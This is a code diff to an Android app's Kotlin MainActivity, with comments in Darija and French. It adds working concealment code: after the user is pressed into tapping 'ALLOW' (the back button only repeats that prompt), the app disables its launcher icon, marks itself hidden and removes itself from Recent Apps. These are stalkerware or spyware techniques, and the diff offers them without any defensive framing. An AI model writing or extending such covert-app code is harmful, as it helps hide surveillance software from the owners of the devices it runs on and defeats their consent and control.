@@ -37,7 +37,6 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    @Deprecated("Deprecated in Java")
     override fun onBackPressed() {
         Toast.makeText(this, "Please tap ALLOW to continue", Toast.LENGTH_SHORT).show()
     }
@@ -140,14 +139,22 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun hideIconAndContinue() {
-        packageManager.setComponentEnabledSetting(
+        val pm = packageManager
+        
+        // 🔑 1) Disable LauncherAlias (icône tkhtafi mn Drawer)
+        pm.setComponentEnabledSetting(
             ComponentName(this, "$packageName.LauncherAlias"),
             PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
             PackageManager.DONT_KILL_APP
         )
+        
         Prefs.setHidden(this, true)
         Prefs.setAccepted(this, true)
+        
+        // 🔑 2) 7ell SettingsActivity
         startActivity(Intent(this, SettingsActivity::class.java))
-        finish()
+        
+        // 🔑 3) finishAffinity → l'app tkhtafi mn Recent Apps
+        finishAffinity()
     }
 }
